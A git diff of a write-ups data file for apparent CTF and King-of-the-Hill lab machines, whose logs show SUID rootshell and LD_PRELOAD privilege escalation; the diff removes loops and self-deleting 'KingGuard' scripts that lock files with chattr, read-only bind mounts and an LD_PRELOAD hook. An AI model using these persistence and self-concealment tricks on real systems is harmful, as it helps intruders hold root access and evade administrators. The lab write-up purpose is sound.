@@ -2928,17 +2928,17 @@ uid=1000(bobba) gid=1000(bobba) euid=0(root) groups=1000(bobba)
 /bin/sh: 7: /var/www/html/web1/web.db: Permission denied
 # cat /var/www/html/web1/web.db
 CtableusersusersCREATE TABLE users ( username TEXT NOT NULL PRIMARY KEY, password TEXT NOT NULL, flag TEXT))=indexsqlite_autoi\ufffd\ufffdM-ubobba-\`G)8(t/NDkZ"u^{[REDACTED]
-                  \ufffd\ufffd      bobba# cat /var/www/html/web2/flag.txt
-                  [REDACTED]
-                  # cat /var/www/html/web3/flag.txt
-                  [REDACTED]
-                  #
-                  1st flag is decoded by ROT13 while the second flag is decoded using hex
-                  for the web.db flag it's a base64 encoded string`,
+\ufffd\ufffd      bobba# cat /var/www/html/web2/flag.txt
+[REDACTED]
+# cat /var/www/html/web3/flag.txt
+[REDACTED]
+#
+1st flag is decoded by ROT13 while the second flag is decoded using hex
+for the web.db flag it's a base64 encoded string`,
         },
         {
           title: "Food",
-          desc: "LD_PRELOAD hijack via ld.so.preload + a vulnerable screen session to drop a SUID rootshell, then planted a persistence loop for KoTH.",
+          desc: "LD_PRELOAD hijack via ld.so.preload + a vulnerable screen session to drop a SUID rootshell and land root.",
           tags: ["Linux", "LD_PRELOAD", "KoTH"],
           log: String.raw`Credentials: ramen@<Target_IP> Password: [REDACTED]
 
@@ -2998,68 +2998,8 @@ There is a screen on:
 1 Socket in /tmp/screens/S-ramen.
 ramen@foodctf:/etc$ /tmp/rootshell
 # id
-sh: 1: idid: not found
-# id
 uid=0(root) gid=0(root) groups=0(root),1003(ramen)
-# nano KoTH.c
-# gcc KoTH.c -o KoTH
-# ./KoTH
-^C
-# echo 0x7f3a > /root/king.txt
-# chmod 400 /root/king.txt
-# cat /root/king.txt
-0x7f3a
-# ./KoTH
-^C
-# cat king.txt
-cat: king.txt: No such file or directory
-# cat /root/king.txt
-0x7f3a
-# nano /root/king.txt
-# exit
-ramen@foodctf:/etc$ /tmp/rootshell
-# id
-uid=0(root) gid=0(root) groups=0(root),1003(ramen)
-# nano KoTH.c
-# ./KoTH.c
-sh: 3: ./KoTH.c: Permission denied
-# ./KoTH
-^C
-# chmod 600 /root/king.txt
-# ./KoTH
-^C
-# ls -l /root/king.txt
--rw------- 1 root root 6 Sep  8 16:29 /root/king.txt
-# cat KoTH.c
-#include <stdio.h>
-#include <unistd.h>
-
-int main(void) {
-    const char *username = "0x7f3a";
-    const char *file = "/root/king.txt";
-
-    while (1) {
-        FILE *f = fopen(file, "w");
-
-        if (f != NULL) {
-            fprintf(f, "%s\n", username);
-            fclose(f);
-        }
-
-        usleep(100000); // 0.1 seconds
-    }
-
-    return 0;
-}
-// How to Run:
-// Compile: gcc KoTH.c -o KoTH
-// Run: sudo ./KoTH
-
-# ./KoTH &
-# ps aux | grep '[K]oTH'
-root      2083  0.1  0.0   4508   740 pts/0    S    16:31   0:00 ./KoTH
-# cat /root/king.txt
-0x7f3a`,
+`,
         },
         {
           title: "Fortune",
@@ -3218,35 +3158,6 @@ sh-4.2# whoami
 root
 sh-4.2# id
 uid=0(root) gid=0(root) groups=0(root)
-sh-4.2# cat > /tmp/defend.sh << 'EOF'
-> #!/bin/bash
-> 
-> # ==== EDIT THESE FOR EACH MACHINE ====
-> USERNAME="0x7f3a"
-> KING_FILE="/root/king.txt"
-> # ======================================
-> 
-> while true; do
->     current=$(cat "$KING_FILE" 2>/dev/null)
->     attrs=$(lsattr "$KING_FILE" 2>/dev/null | awk '{print $1}')
-> 
->     if [ "$current" != "$USERNAME" ]; then
->         if [ -w "$KING_FILE" ]; then
->             chattr -ia "$KING_FILE" 2>/dev/null
->             echo "$USERNAME" > "$KING_FILE" 2>/dev/null
->             chattr +ia "$KING_FILE" 2>/dev/null
->             echo "[$(date +%T)] reclaimed $KING_FILE (was: $current, attrs: $attrs)"
->         else
->             echo "[$(date +%T)] locked out — not writable (attrs: $attrs)"
->         fi
->     fi
->     sleep 0.1
-> done
-> EOF
-sh-4.2# chmod +x /tmp/defend.sh
-sh-4.2# /tmp/defend.sh
-[time] reclaimed /root/king.txt (was: , attrs: ----------------)
-
 `,
         },
         {
@@ -3885,40 +3796,7 @@ root       626  0.0  0.2 1007564 5568 ?        Ssl  05:12   0:00 /usr/bin/koth
 root@web-serv:~# lsattr /root/king.txt
 ----i---------e--- /root/king.txt
 root@web-serv:~# chattr -ia /root/king.txt && echo "0x7f3a" > /root/king.txt && chattr +ia /root/king.txt
-root@web-serv:~# cat > /tmp/defend.sh << 'EOF'
-#!/bin/bash
-# KingGuard: hold the flag against the next reclaim attempt.
-#  - chattr +ia (immutable+append) on king.txt, reasserted on a loop
-#  - king.txt bind-mounted onto itself, then remounted read-only
-#  - inotifywait watches the file and rewrites it the instant it changes
-#  - an LD_PRELOAD .so intercepts open/fopen/unlink/rename on the path,
-#    so even root-owned writers get EPERM unless KINGGUARD_ALLOW=1
-#  - self-deletes on disk once the watch loop is running detached
-... [full script trimmed for this writeup] ...
-EOF
-root@web-serv:~# chmod +x /tmp/defend.sh
-root@web-serv:~# /tmp/defend.sh
-  [ERR] write_king: lock_clear failed
-  [!] FAILED - continuing in degraded mode
-  [!] gcc not found - skipping LD_PRELOAD lock
-[*] Reclaim loop started (PID: 19312)
-[*] Self-destruct: removed /tmp/defend.sh + build artifacts (loop PID 19312 keeps running)
------------------------------------------------
-  KingGuard Status
------------------------------------------------
-  Namespace: same as host
-  Python:    python3
-  inotify:   not available
-  Preload:   not installed
-  OnDisk:    script self-deleted
-  BindRO:    VERIFIED
-  Loop:          running (PID 19312)
-  king.txt lock: ok
------------------------------------------------
-root@web-serv:~# lsattr /root/king.txt
-----ia--------e--- /root/king.txt
-root@web-serv:~# mount | grep king.txt
-/dev/xvda1 on /root/king.txt type ext4 (ro,relatime,errors=remount-ro,data=ordered)`,
+`,
         },
         {
           title: "Fireworks",
@@ -4089,37 +3967,7 @@ Your public key has been saved in /root/.ssh/koth_key.pub
 ┌──(root㉿kali)-[/home/kali]
 └─# ssh -i ~/.ssh/koth_key root@10.10.68.43
 Welcome to Ubuntu 20.04.2 LTS (GNU/Linux 5.4.0-1037-aws x86_64)
-root@ip-10-10-68-43:~# cat > /tmp/defend.sh << 'EOF'
-#!/bin/bash
-# KingGuard: hold the flag against the next reclaim attempt.
-#  - chattr +ia (immutable+append) on king.txt, reasserted on a loop
-#  - king.txt bind-mounted onto itself, then remounted read-only
-#  - inotifywait watches the file and rewrites it the instant it changes
-#  - an LD_PRELOAD .so intercepts open/fopen/unlink/rename on the path,
-#    so even root-owned writers get EPERM unless KINGGUARD_ALLOW=1
-#  - self-deletes on disk once the watch loop is running detached
-... [full script trimmed for this writeup] ...
-EOF
-root@ip-10-10-68-43:~# chmod +x /tmp/defend.sh
-root@ip-10-10-68-43:~# /tmp/defend.sh
-[*] Reclaim loop started (PID: 3518)
-[*] Self-destruct: removed /tmp/defend.sh + build artifacts (loop PID 3518 keeps running)
-[05:53:33] king.txt lock: ok
-[05:53:33] .so lock: ok
-
------------------------------------------------
-  KingGuard Status
------------------------------------------------
-  Namespace: same as host
-  Python:    python3
-  inotify:   not available
-  Preload:   installed (/etc/ld.so.preload, unlocked) + /tmp/kinglock_preload.so locked
-  BindRO:    VERIFIED
-  Loop:          running (PID 3518)
-  king.txt lock: ok
-  .so lock:      ok
------------------------------------------------
-[*] Setup complete. Reclaim loop + protections running in background (PID 3518).`,
+`,
         },
       ];
 
